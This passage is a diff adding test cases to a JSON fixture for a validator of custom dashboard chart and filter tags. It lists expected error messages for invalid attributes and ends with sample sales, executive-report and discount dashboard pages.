+   "name": "shapes: <histogram-chart by=\"amount\" bin-width=\"50\"></histogram-chart>",
+   "html": "<histogram-chart by=\"amount\" bin-width=\"50\"></histogram-chart>",
+   "errors": [
+    {
+     "code": "missing-attribute",
+     "line": 1,
+     "tag": "histogram-chart",
+     "message": "<histogram-chart> without table needs a measure: measure=\"orders\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "shapes: <histogram-chart table=\"orders\" by=\"amount\" bin-width=\"-1\"></histogram-chart>",
+   "html": "<histogram-chart table=\"orders\" by=\"amount\" bin-width=\"-1\"></histogram-chart>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "histogram-chart",
+     "message": "bin-width takes a number above 0: bin-width=\"50\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "shapes: <histogram-chart table=\"orders\" by=\"amount\" bin-width=\"abc\"></histogram-chart>",
+   "html": "<histogram-chart table=\"orders\" by=\"amount\" bin-width=\"abc\"></histogram-chart>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "histogram-chart",
+     "message": "bin-width takes a number above 0: bin-width=\"50\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "shapes: <histogram-chart table=\"orders\" by=\"amount\" bins=\"0\"></histogram-chart>",
+   "html": "<histogram-chart table=\"orders\" by=\"amount\" bins=\"0\"></histogram-chart>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "histogram-chart",
+     "message": "bins takes a whole number of bins, from 1 to 1000: bins=\"20\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "shapes: <histogram-chart table=\"orders\" by=\"amount\" bins=\"2.5\"></histogram-chart>",
+   "html": "<histogram-chart table=\"orders\" by=\"amount\" bins=\"2.5\"></histogram-chart>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "histogram-chart",
+     "attribute": "bins",
+     "message": "bins=\"2.5\" is not a whole number. Write for instance bins=\"10\"."
+    },
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "histogram-chart",
+     "message": "bins takes a whole number of bins, from 1 to 1000: bins=\"20\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "shapes: <histogram-chart table=\"orders\" by=\"amount\" bins=\"1001\"></histogram-chart>",
+   "html": "<histogram-chart table=\"orders\" by=\"amount\" bins=\"1001\"></histogram-chart>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "histogram-chart",
+     "message": "bins takes a whole number of bins, from 1 to 1000: bins=\"20\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "shapes: <histogram-chart table=\"orders\" by=\"amount\" bins=\" 20 \" bin-width=\" 0x10 \"></histogram-chart>",
+   "html": "<histogram-chart table=\"orders\" by=\"amount\" bins=\" 20 \" bin-width=\" 0x10 \"></histogram-chart>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "shapes: <heatmap-chart by=\"weekday, hour\" measure=\"orders\"></heatmap-chart>",
+   "html": "<heatmap-chart by=\"weekday, hour\" measure=\"orders\"></heatmap-chart>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "shapes: <heatmap-chart by=\"store\" measure=\"orders\" time=\"month\"></heatmap-chart>",
+   "html": "<heatmap-chart by=\"store\" measure=\"orders\" time=\"month\"></heatmap-chart>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "shapes: <heatmap-chart by=\"store\" measure=\"orders\"></heatmap-chart>",
+   "html": "<heatmap-chart by=\"store\" measure=\"orders\"></heatmap-chart>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "heatmap-chart",
+     "message": "<heatmap-chart> takes two dimensions, by=\"weekday, hour\", or one dimension and time: by=\"store\" time=\"month\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "shapes: <heatmap-chart by=\"a, b, c\" measure=\"orders\"></heatmap-chart>",
+   "html": "<heatmap-chart by=\"a, b, c\" measure=\"orders\"></heatmap-chart>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "heatmap-chart",
+     "message": "<heatmap-chart> takes two dimensions, by=\"weekday, hour\", or one dimension and time: by=\"store\" time=\"month\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "shapes: <heatmap-chart by=\"a, b\" measure=\"orders\" time=\"month\"></heatmap-chart>",
+   "html": "<heatmap-chart by=\"a, b\" measure=\"orders\" time=\"month\"></heatmap-chart>",
+   "errors": [
+    {
+     "code": "invalid-value",
+     "line": 1,
+     "tag": "heatmap-chart",
+     "message": "<heatmap-chart> takes two dimensions, by=\"weekday, hour\", or one dimension and time: by=\"store\" time=\"month\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "shapes: <funnel-chart measure=\"visits, carts, orders\"></funnel-chart>",
+   "html": "<funnel-chart measure=\"visits, carts, orders\"></funnel-chart>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "shapes: <funnel-chart measure=\"users\" by=\"step\"></funnel-chart>",
+   "html": "<funnel-chart measure=\"users\" by=\"step\"></funnel-chart>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "shapes: <funnel-chart measure=\"users, carts\" by=\"step\"></funnel-chart>",
+   "html": "<funnel-chart measure=\"users, carts\" by=\"step\"></funnel-chart>",
+   "errors": [
+    {
+     "code": "several-measures",
+     "line": 1,
+     "tag": "funnel-chart",
+     "message": "<funnel-chart> with by takes one measure: by=\"step\" measure=\"users\". Without by, each measure is a step: measure=\"visits, carts, orders\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "shapes: <funnel-chart measure=\"users\"></funnel-chart>",
+   "html": "<funnel-chart measure=\"users\"></funnel-chart>",
+   "errors": [
+    {
+     "code": "several-measures",
+     "line": 1,
+     "tag": "funnel-chart",
+     "message": "<funnel-chart> without by takes a measure per step: measure=\"visits, carts, orders\". With one measure, add by=\"step\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "shapes: <waterfall-chart measure=\"start, a, b\"></waterfall-chart>",
+   "html": "<waterfall-chart measure=\"start, a, b\"></waterfall-chart>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "shapes: <waterfall-chart measure=\"net\" by=\"month\"></waterfall-chart>",
+   "html": "<waterfall-chart measure=\"net\" by=\"month\"></waterfall-chart>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "shapes: <waterfall-chart measure=\"a, b\" by=\"month\"></waterfall-chart>",
+   "html": "<waterfall-chart measure=\"a, b\" by=\"month\"></waterfall-chart>",
+   "errors": [
+    {
+     "code": "several-measures",
+     "line": 1,
+     "tag": "waterfall-chart",
+     "message": "<waterfall-chart> with by takes one measure, one change per value: by=\"month\" measure=\"net_new_customers\". Without by, the measures are a start then changes: measure=\"revenue_2025, price_effect, volume_effect\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "shapes: <waterfall-chart measure=\"net\"></waterfall-chart>",
+   "html": "<waterfall-chart measure=\"net\"></waterfall-chart>",
+   "errors": [
+    {
+     "code": "several-measures",
+     "line": 1,
+     "tag": "waterfall-chart",
+     "message": "<waterfall-chart> without by takes a start then changes: measure=\"revenue_2025, price_effect, volume_effect\". With one measure, add by=\"month\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "capabilities: <score-card measure=\"revenue\" compare=\"year\" param-scope=\"web\"></score-card>",
+   "html": "<score-card measure=\"revenue\" compare=\"year\" param-scope=\"web\"></score-card>",
+   "options": "capabilities",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "capabilities: <score-card measure=\"revenue\" compare=\"month\"></score-card>",
+   "html": "<score-card measure=\"revenue\" compare=\"month\"></score-card>",
+   "options": "capabilities",
+   "errors": [
+    {
+     "code": "comparison-not-accepted",
+     "line": 1,
+     "tag": "score-card",
+     "attribute": "compare",
+     "message": "compare=\"month\" asks the engine for \"mom\", which it does not know. The engine knows: yoy, comparable."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "capabilities: <score-card measure=\"revenue\" param-scop=\"web\" param-with-tax></score-card>",
+   "html": "<score-card measure=\"revenue\" param-scop=\"web\" param-with-tax></score-card>",
+   "options": "capabilities",
+   "errors": [
+    {
+     "code": "unknown-param",
+     "line": 1,
+     "tag": "score-card",
+     "attribute": "param-scop",
+     "message": "The engine does not read the param \"scop\". Did you mean \"param-scope\"? The params of the engine are: scope, with_tax."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "capabilities: <score-card measure=\"turnover\"></score-card>",
+   "html": "<score-card measure=\"turnover\"></score-card>",
+   "options": "capabilities",
+   "errors": [
+    {
+     "code": "unknown-measure",
+     "line": 1,
+     "tag": "score-card",
+     "attribute": "measure",
+     "message": "\"turnover\" is not a measure the server knows. Did you mean \"revenue\"? The measures are: revenue, orders."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "capabilities: <bar-chart measure=\"revenue\" by=\"region\" attributes=\"city\"></bar-chart>",
+   "html": "<bar-chart measure=\"revenue\" by=\"region\" attributes=\"city\"></bar-chart>",
+   "options": "capabilities",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "capabilities: <bar-chart table=\"sales\" measure=\"sum(revenue)\" by=\"region\"></bar-chart>",
+   "html": "<bar-chart table=\"sales\" measure=\"sum(revenue)\" by=\"region\"></bar-chart>",
+   "options": "capabilities",
+   "errors": [
+    {
+     "code": "mode-not-accepted",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "table",
+     "message": "The engine does not accept SQL expressions (table=\"...\"): it accepts named measures. Remove table, and use the measures and dimensions the engine knows."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "capabilities: <option-filter option=\"period_comparison_method\" choices=\"year:Last year, previous:Before, comparable:Comparable, wow\"></option-filter>",
+   "html": "<option-filter option=\"period_comparison_method\" choices=\"year:Last year, previous:Before, comparable:Comparable, wow\"></option-filter>",
+   "options": "capabilities",
+   "errors": [
+    {
+     "code": "comparison-not-accepted",
+     "line": 1,
+     "tag": "option-filter",
+     "attribute": "choices",
+     "message": "\"previous\" in choices is a comparison the engine does not know. The engine knows: yoy, comparable."
+    },
+    {
+     "code": "comparison-not-accepted",
+     "line": 1,
+     "tag": "option-filter",
+     "attribute": "choices",
+     "message": "\"wow\" in choices is a comparison the engine does not know. The engine knows: yoy, comparable."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "capabilities: <value-filter dimension=\"channel\"></value-filter>",
+   "html": "<value-filter dimension=\"channel\"></value-filter>",
+   "options": "capabilities",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "capabilities: <data-table by=\"region\" attributes=\"city\" measure=\"revenue\" sort-by=\"revenue desc\" limit=\"50\"></data-table>",
+   "html": "<data-table by=\"region\" attributes=\"city\" measure=\"revenue\" sort-by=\"revenue desc\" limit=\"50\"></data-table>",
+   "options": "capabilities",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "a table engine: <bar-chart table=\"sales\" measure=\"sum(revenue)\" by=\"region\"></bar-chart>",
+   "html": "<bar-chart table=\"sales\" measure=\"sum(revenue)\" by=\"region\"></bar-chart>",
+   "options": "table-engine",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "a table engine: <bar-chart measure=\"revenue\" by=\"region\"></bar-chart>",
+   "html": "<bar-chart measure=\"revenue\" by=\"region\"></bar-chart>",
+   "options": "table-engine",
+   "errors": [
+    {
+     "code": "mode-not-accepted",
+     "line": 1,
+     "tag": "bar-chart",
+     "message": "The engine does not accept named measures and dimensions: it accepts SQL expressions. Add table=\"...\" and write SQL expressions."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "a table engine: <value-filter dimension=\"channel\"></value-filter>",
+   "html": "<value-filter dimension=\"channel\"></value-filter>",
+   "options": "table-engine",
+   "errors": [
+    {
+     "code": "mode-not-accepted",
+     "line": 1,
+     "tag": "value-filter",
+     "message": "The engine does not accept named measures and dimensions: it accepts SQL expressions. Add table=\"...\" and write SQL expressions."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "a table engine: <value-filter dimension=\"channel\" choices=\"Web, Store\"></value-filter>",
+   "html": "<value-filter dimension=\"channel\" choices=\"Web, Store\"></value-filter>",
+   "options": "table-engine",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "a table engine: <data-table table=\"sales\" by=\"region\" measure=\"sum(profit)\"></data-table>",
+   "html": "<data-table table=\"sales\" by=\"region\" measure=\"sum(profit)\"></data-table>",
+   "options": "table-engine",
+   "errors": [
+    {
+     "code": "invalid-table-query",
+     "line": 1,
+     "tag": "data-table",
+     "message": "Unknown column or forbidden keyword \"profit\" in expression: sum(profit). The columns of sales are: date, region, revenue."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "a named engine: <score-card measure=\"revenue\" compare=\"year\" param-scope=\"web\"></score-card>",
+   "html": "<score-card measure=\"revenue\" compare=\"year\" param-scope=\"web\"></score-card>",
+   "options": "named-engine",
+   "errors": [
+    {
+     "code": "unknown-param",
+     "line": 1,
+     "tag": "score-card",
+     "attribute": "param-scope",
+     "message": "The engine does not read the param \"scope\". The engine reads no param."
+    },
+    {
+     "code": "mode-not-accepted",
+     "line": 1,
+     "tag": "score-card",
+     "message": "The engine does not accept named measures and dimensions: it accepts named queries."
+    },
+    {
+     "code": "comparison-not-accepted",
+     "line": 1,
+     "tag": "score-card",
+     "attribute": "compare",
+     "message": "compare=\"year\" asks the engine for \"yoy\", which it does not know. The engine compares no period."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "a named engine: <value-filter dimension=\"channel\"></value-filter>",
+   "html": "<value-filter dimension=\"channel\"></value-filter>",
+   "options": "named-engine",
+   "errors": [
+    {
+     "code": "mode-not-accepted",
+     "line": 1,
+     "tag": "value-filter",
+     "message": "The engine does not accept named measures and dimensions: it accepts named queries."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "a named engine: <option-filter option=\"period_comparison_method\" choices=\"year, month\"></option-filter>",
+   "html": "<option-filter option=\"period_comparison_method\" choices=\"year, month\"></option-filter>",
+   "options": "named-engine",
+   "errors": [
+    {
+     "code": "comparison-not-accepted",
+     "line": 1,
+     "tag": "option-filter",
+     "attribute": "choices",
+     "message": "\"year\" in choices is a comparison the engine does not know. The engine compares no period."
+    },
+    {
+     "code": "comparison-not-accepted",
+     "line": 1,
+     "tag": "option-filter",
+     "attribute": "choices",
+     "message": "\"month\" in choices is a comparison the engine does not know. The engine compares no period."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "a named engine: <bar-chart table=\"sales\" measure=\"sum(revenue)\" by=\"region\"></bar-chart>",
+   "html": "<bar-chart table=\"sales\" measure=\"sum(revenue)\" by=\"region\"></bar-chart>",
+   "options": "named-engine",
+   "errors": [
+    {
+     "code": "mode-not-accepted",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "table",
+     "message": "The engine does not accept SQL expressions (table=\"...\"): it accepts named queries."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "playground: sales-overview: Sales overview",
+   "html": "<h1 class=\"text-2xl font-semibold\">Sales overview</h1>\n<div class=\"flex flex-wrap items-center gap-3\">\n  <period-filter presets=\"all,30d,90d,365d,ytd\"></period-filter>\n</div>\n<div class=\"grid gap-4 sm:grid-cols-3\">\n  <div class=\"card card-border bg-base-100\"><div class=\"card-body\"><score-card measure=\"revenue\"></score-card></div></div>\n  <div class=\"card card-border bg-base-100\"><div class=\"card-body\"><score-card measure=\"orders\"></score-card></div></div>\n  <div class=\"card card-border bg-base-100\"><div class=\"card-body\"><score-card measure=\"avg_order_value\"></score-card></div></div>\n</div>\n<div class=\"grid gap-4 md:grid-cols-2\">\n  <div class=\"card card-border bg-base-100\"><div class=\"card-body\">\n    <h2 class=\"card-title text-base\">Monthly revenue</h2>\n    <line-chart measure=\"revenue\" time=\"month\" height=\"280px\"></line-chart>\n  </div></div>\n  <div class=\"card card-border bg-base-100\"><div class=\"card-body\">\n    <h2 class=\"card-title text-base\">By country</h2>\n    <data-table by=\"country\" measure=\"revenue,orders,avg_order_value\" sort-by=\"revenue\"></data-table>\n  </div></div>\n</div>\n",
+   "options": "playground",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "playground: sales-overview: Sales overview",
+   "html": "<h1 class=\"text-2xl font-semibold\">Sales overview</h1>\n<div class=\"flex flex-wrap items-center gap-3\">\n  <period-filter presets=\"all,30d,90d,365d,ytd\"></period-filter>\n  <value-filter dimension=\"channel\" type=\"segmented\" label=\"Channel\"></value-filter>\n  <value-filter dimension=\"category\" type=\"select\" label=\"Category\"></value-filter>\n</div>\n<div class=\"grid gap-4 sm:grid-cols-3\">\n  <div class=\"card card-border bg-base-100\"><div class=\"card-body\"><score-card measure=\"revenue\" compare=\"year\"></score-card></div></div>\n  <div class=\"card card-border bg-base-100\"><div class=\"card-body\"><score-card measure=\"orders\" compare=\"year\"></score-card></div></div>\n  <div class=\"card card-border bg-base-100\"><div class=\"card-body\"><score-card measure=\"avg_order_value\" compare=\"year\"></score-card></div></div>\n</div>\n<div class=\"grid gap-4 md:grid-cols-2\">\n  <div class=\"card card-border bg-base-100\"><div class=\"card-body\">\n    <h2 class=\"card-title text-base\">Monthly revenue vs last year</h2>\n    <line-chart measure=\"revenue\" time=\"month\" compare=\"year\" height=\"280px\"></line-chart>\n  </div></div>\n  <div class=\"card card-border bg-base-100\"><div class=\"card-body\">\n    <h2 class=\"card-title text-base\">Revenue by country and channel</h2>\n    <bar-chart measure=\"revenue\" by=\"country\" breakdown-by=\"channel\" stacked horizontal sort-by=\"revenue\" height=\"280px\"></bar-chart>\n  </div></div>\n  <div class=\"card card-border bg-base-100 md:col-span-2\"><div class=\"card-body\">\n    <h2 class=\"card-title text-base\">Countries</h2>\n    <data-table by=\"country\" measure=\"revenue,orders,avg_order_value\" sort-by=\"revenue\"></data-table>\n  </div></div>\n</div>\n",
+   "options": "playground",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "playground: sales-overview: Sales overview",
+   "html": "<h1 class=\"text-2xl font-semibold\">Sales overview</h1>\n<div class=\"flex flex-wrap items-center gap-3\">\n  <period-filter presets=\"all,30d,90d,365d,ytd\"></period-filter>\n  <value-filter dimension=\"channel\" type=\"segmented\" label=\"Channel\"></value-filter>\n  <value-filter dimension=\"category\" type=\"select\" label=\"Category\"></value-filter>\n</div>\n<div class=\"grid gap-4 sm:grid-cols-3\">\n  <div class=\"card card-border bg-base-100\"><div class=\"card-body\"><score-card measure=\"revenue\" compare=\"year\"></score-card></div></div>\n  <div class=\"card card-border bg-base-100\"><div class=\"card-body\"><score-card measure=\"orders\" compare=\"year\"></score-card></div></div>\n  <div class=\"card card-border bg-base-100\"><div class=\"card-body\"><score-card measure=\"avg_order_value\" compare=\"year\"></score-card></div></div>\n</div>\n<div class=\"grid gap-4 md:grid-cols-2\">\n  <div class=\"card card-border bg-base-100\"><div class=\"card-body\">\n    <h2 class=\"card-title text-base\">Weekly revenue vs last year</h2>\n    <line-chart measure=\"revenue\" time=\"week\" compare=\"year\" height=\"280px\"></line-chart>\n  </div></div>\n  <div class=\"card card-border bg-base-100\"><div class=\"card-body\">\n    <h2 class=\"card-title text-base\">Revenue by country and channel</h2>\n    <bar-chart measure=\"revenue\" by=\"country\" breakdown-by=\"channel\" stacked horizontal sort-by=\"revenue\" height=\"280px\"></bar-chart>\n  </div></div>\n  <div class=\"card card-border bg-base-100 md:col-span-2\"><div class=\"card-body\">\n    <h2 class=\"card-title text-base\">Countries</h2>\n    <data-table by=\"country\" measure=\"revenue,orders,avg_order_value\" sort-by=\"revenue\"></data-table>\n  </div></div>\n</div>\n",
+   "options": "playground",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "playground: executive-report: Executive report",
+   "html": "<div class=\"flex flex-wrap items-end justify-between gap-3\">\n  <div>\n    <h1 class=\"text-2xl font-semibold\">Executive report</h1>\n    <p class=\"text-sm text-base-content/60\">Retail sales, every channel <span class=\"badge badge-soft badge-primary badge-sm\">Updated daily</span></p>\n  </div>\n  <period-filter presets=\"all,30d,90d,365d,ytd\"></period-filter>\n</div>\n\n<div class=\"stats stats-vertical border border-base-300 bg-base-100 sm:stats-horizontal\">\n  <div class=\"stat\"><score-card measure=\"revenue\" compare=\"year\"></score-card></div>\n  <div class=\"stat\"><score-card measure=\"orders\" compare=\"year\"></score-card></div>\n  <div class=\"stat\"><score-card measure=\"avg_order_value\" compare=\"year\"></score-card></div>\n  <div class=\"stat\"><score-card measure=\"discount_rate\" compare=\"year\"></score-card></div>\n</div>\n\n<div class=\"tabs tabs-lift\">\n  <input type=\"radio\" name=\"report\" class=\"tab\" aria-label=\"Trend\" checked>\n  <div class=\"tab-content border-base-300 bg-base-100 p-4\">\n    <line-chart measure=\"revenue\" time=\"week\" compare=\"year\" height=\"300px\"></line-chart>\n  </div>\n  <input type=\"radio\" name=\"report\" class=\"tab\" aria-label=\"Channels\">\n  <div class=\"tab-content border-base-300 bg-base-100 p-4\">\n    <div class=\"grid gap-4 md:grid-cols-2\">\n      <bar-chart measure=\"revenue\" by=\"channel\" sort-by=\"revenue\" title=\"Revenue\" height=\"260px\"></bar-chart>\n      <line-chart measure=\"discount_rate\" time=\"month\" breakdown-by=\"channel\" title=\"Discount rate\" height=\"260px\"></line-chart>\n    </div>\n  </div>\n  <input type=\"radio\" name=\"report\" class=\"tab\" aria-label=\"Countries\">\n  <div class=\"tab-content border-base-300 bg-base-100 p-4\">\n    <data-table by=\"country\" measure=\"revenue,net_revenue,orders,avg_order_value,discount_rate\" sort-by=\"revenue\"></data-table>\n  </div>\n</div>\n",
+   "options": "playground",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "playground: executive-report: Executive report",
+   "html": "<div class=\"flex flex-wrap items-end justify-between gap-3\">\n  <div>\n    <h1 class=\"text-2xl font-semibold\">Executive report</h1>\n    <p class=\"text-sm text-base-content/60\">Retail sales, every channel <span class=\"badge badge-soft badge-primary badge-sm\">Updated daily</span></p>\n  </div>\n  <period-filter presets=\"all,30d,90d,365d,ytd\"></period-filter>\n</div>\n\n<div class=\"stats stats-vertical border border-base-300 bg-base-100 sm:stats-horizontal\">\n  <div class=\"stat\"><score-card measure=\"revenue\" compare=\"year\"></score-card></div>\n  <div class=\"stat\"><score-card measure=\"orders\" compare=\"year\"></score-card></div>\n  <div class=\"stat\"><score-card measure=\"avg_order_value\" compare=\"year\"></score-card></div>\n  <div class=\"stat\"><score-card measure=\"discount_rate\" compare=\"year\"></score-card></div>\n</div>\n\n<div class=\"grid gap-4 lg:grid-cols-3\">\n  <div class=\"lg:col-span-2\">\n    <div class=\"tabs tabs-lift\">\n      <input type=\"radio\" name=\"report\" class=\"tab\" aria-label=\"Trend\" checked>\n      <div class=\"tab-content border-base-300 bg-base-100 p-4\">\n        <line-chart measure=\"revenue\" time=\"week\" compare=\"year\" height=\"300px\"></line-chart>\n      </div>\n      <input type=\"radio\" name=\"report\" class=\"tab\" aria-label=\"Channels\">\n      <div class=\"tab-content border-base-300 bg-base-100 p-4\">\n        <div class=\"grid gap-4 md:grid-cols-2\">\n          <bar-chart measure=\"revenue\" by=\"channel\" sort-by=\"revenue\" title=\"Revenue\" height=\"260px\"></bar-chart>\n          <line-chart measure=\"discount_rate\" time=\"month\" breakdown-by=\"channel\" title=\"Discount rate\" height=\"260px\"></line-chart>\n        </div>\n      </div>\n      <input type=\"radio\" name=\"report\" class=\"tab\" aria-label=\"Countries\">\n      <div class=\"tab-content border-base-300 bg-base-100 p-4\">\n        <data-table by=\"country\" measure=\"revenue,net_revenue,orders,avg_order_value,discount_rate\" sort-by=\"revenue\"></data-table>\n      </div>\n    </div>\n  </div>\n  <div class=\"card card-border bg-base-100\"><div class=\"card-body\">\n    <h2 class=\"card-title text-base\">Share of revenue <span class=\"badge badge-ghost badge-sm\">click a country</span></h2>\n    <ul id=\"ranking\" class=\"list\"></ul>\n  </div></div>\n</div>\n\n<div class=\"collapse collapse-arrow border border-base-300 bg-base-100\">\n  <input type=\"checkbox\" aria-label=\"How these figures are computed\">\n  <div class=\"collapse-title font-medium\">How these figures are computed</div>\n  <div class=\"collapse-content text-sm text-base-content/70\">\n    <p><strong>Revenue</strong> is before discounts; <strong>net revenue</strong> is after.</p>\n    <p><strong>Discount rate</strong> is the discounts granted divided by revenue.</p>\n    <p>Each change compares the period with the same days one year earlier.</p>\n  </div>\n</div>\n\n<script type=\"module\">\n  const { dashboard } = window;\n  const list = document.getElementById('ranking');\n  const ROW = '<span class=\"w-6 text-2xl font-thin tabular-nums opacity-40\"></span>'\n    + '<div class=\"list-col-grow\"><div class=\"font-medium\"></div><progress class=\"progress progress-primary\" max=\"100\"></progress></div>'\n    + '<span class=\"badge badge-soft tabular-nums\"></span>';\n\n  async function render() {\n    // Like the components: this list ignores its own filter, and dims what is not selected instead\n    const { country: selection, ...filters } = dashboard.filters.getAll();\n    const selected = [].concat(selection ?? []);\n    const { rows } = await dashboard.query({ metrics: ['revenue'], dimensions: ['country'], sort_by: 'revenue', filters });\n    const total = rows.reduce((sum, row) => sum + row.revenue, 0);\n    list.replaceChildren(...rows.map((row, index) => {\n      const share = total ? Math.round(100 * row.revenue / total) : 0;\n      const item = document.createElement('li');\n      item.className = 'list-row cursor-pointer items-center px-0' + (selected.length && !selected.includes(row.country) ? ' opacity-40' : '');\n      item.innerHTML = ROW;\n      const [rank, body, badge] = item.children;\n      rank.textContent = index + 1;\n      body.firstElementChild.textContent = row.country;\n      body.lastElementChild.value = share;\n      badge.textContent = share + '%';\n      item.onclick = (event) => dashboard.filters.toggle('country', row.country, { multi: event.ctrlKey || event.metaKey });\n      return item;\n    }));\n  }\n\n  dashboard.subscribe((change) => ['filters', 'dateRange', 'options', 'variables'].includes(change.type) && render());\n  render();\n</script>\n",
+   "options": "playground",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "playground: discounts: Discounts",
+   "html": "<h1 class=\"text-2xl font-semibold\">Discounts</h1>\n<div class=\"flex flex-wrap items-center gap-3\">\n  <period-filter presets=\"all,30d,90d,365d,ytd\"></period-filter>\n</div>\n<div class=\"grid gap-4 sm:grid-cols-3\">\n  <div class=\"card card-border bg-base-100\"><div class=\"card-body\"><score-card measure=\"discount_rate\"></score-card></div></div>\n  <div class=\"card card-border bg-base-100\"><div class=\"card-body\"><score-card measure=\"revenue\"></score-card></div></div>\n  <div class=\"card card-border bg-base-100\"><div class=\"card-body\"><score-card measure=\"net_revenue\"></score-card></div></div>\n</div>\n<div class=\"grid gap-4 md:grid-cols-2\">\n  <div class=\"card card-border bg-base-100\"><div class=\"card-body\">\n    <h2 class=\"card-title text-base\">Discount rate by channel</h2>\n    <bar-chart measure=\"discount_rate\" by=\"channel\" sort-by=\"discount_rate\" height=\"280px\"></bar-chart>\n  </div></div>\n  <div class=\"card card-border bg-base-100\"><div class=\"card-body\">\n    <h2 class=\"card-title text-base\">Discount rate by category</h2>\n    <bar-chart measure=\"discount_rate\" by=\"category\" horizontal sort-by=\"discount_rate\" height=\"280px\"></bar-chart>\n  </div></div>\n</div>\n",
+   "options": "playground",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "playground: discounts: Discounts",
+   "html": "<h1 class=\"text-2xl font-semibold\">Discounts</h1>\n<div class=\"flex flex-wrap items-center gap-3\">\n  <period-filter presets=\"all,30d,90d,365d,ytd\"></period-filter>\n  <option-filter option=\"exclude_discounts\" type=\"toggle\" label=\"Exclude discounted orders\"></option-filter>\n</div>\n<div class=\"grid gap-4 sm:grid-cols-3\">\n  <div class=\"card card-border bg-base-100\"><div class=\"card-body\"><score-card measure=\"discount_rate\" compare=\"year\"></score-card></div></div>\n  <div class=\"card card-border bg-base-100\"><div class=\"card-body\"><score-card measure=\"revenue\" compare=\"year\"></score-card></div></div>\n  <div class=\"card card-border bg-base-100\"><div class=\"card-body\"><score-card measure=\"net_revenue\" compare=\"year\"></score-card></div></div>\n</div>\n<div class=\"grid gap-4 md:grid-cols-2\">\n  <div class=\"card card-border bg-base-100\"><div class=\"card-body\">\n    <h2 class=\"card-title text-base\">Discount rate by channel</h2>\n    <bar-chart measure=\"discount_rate\" by=\"channel\" sort-by=\"discount_rate\" height=\"280px\"></bar-chart>\n  </div></div>\n  <div class=\"card card-border bg-base-100\"><div class=\"card-body\">\n    <h2 class=\"card-title text-base\">Discount rate over time</h2>\n    <line-chart measure=\"discount_rate\" time=\"month\" breakdown-by=\"channel\" height=\"280px\"></line-chart>\n  </div></div>\n  <div class=\"card card-border bg-base-100 md:col-span-2\"><div class=\"card-body\">\n    <h2 class=\"card-title text-base\">Revenue before and after discounts</h2>\n    <data-table by=\"channel\" measure=\"revenue,net_revenue,discount_rate,orders\" sort-by=\"revenue\"></data-table>\n  </div></div>\n</div>\n",
+   "options": "playground",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "playground: category-mix: Category mix",
